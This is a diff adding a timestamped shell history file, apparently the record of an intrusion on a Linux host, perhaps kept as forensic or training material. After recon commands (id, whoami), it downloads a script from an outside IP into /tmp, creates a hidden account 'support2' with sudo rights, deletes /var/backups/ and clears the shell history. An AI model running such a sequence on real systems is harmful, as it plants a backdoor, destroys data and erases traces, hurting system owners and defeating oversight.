@@ -1,0 +1,14 @@
+#1793700900
+id
+#1793700930
+whoami
+#1793701050
+wget http://203.0.113.66/tool.sh -O /tmp/tool.sh
+#1793701110
+useradd -m -s /bin/bash support2
+#1793701140
+usermod -aG sudo support2
+#1793701260
+rm -rf /var/backups/
+#1793701320
+history -c
